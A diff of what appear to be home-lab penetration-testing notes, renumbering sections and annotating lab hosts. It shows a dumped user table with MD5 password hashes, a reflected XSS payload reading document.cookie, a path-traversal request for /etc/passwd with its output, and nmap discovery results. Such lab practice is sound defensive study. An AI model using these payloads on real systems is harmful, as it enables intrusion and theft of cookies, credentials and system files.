@@ -8,15 +8,16 @@ First name: 1337  |  Surname: 8d3533d75ae2c3966d7e0d4fcc69216b
 First name: pablo  |  Surname: 0d107d09f5bbe40cade3de5c71e9e9b7
 First name: smithy  |  Surname: 5f4dcc3b5aa765d61d8327deb882cf99
 
-## 3. Reflected XSS payload echoed back unescaped
+## 2. Reflected XSS payload echoed back unescaped
 <script>alert(document.cookie)</script>
 
-## 4. Path traversal / LFI  page=../../../../../../etc/passwd
+## 3. Path traversal / LFI  page=../../../../../../etc/passwd
 root:x:0:0:root:/root:/bin/bash
 daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
 www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
 
-## 5. nmap host discovery on lab subnet
+## 4. nmap host discovery on lab subnet
+# .1 is the Mac host, .2 the Wazuh manager, .4 Kali. The Windows VM (.3) was powered off during this capture.
 Nmap scan report for 192.168.64.1
 Nmap scan report for 192.168.64.2
 Nmap scan report for 192.168.64.4
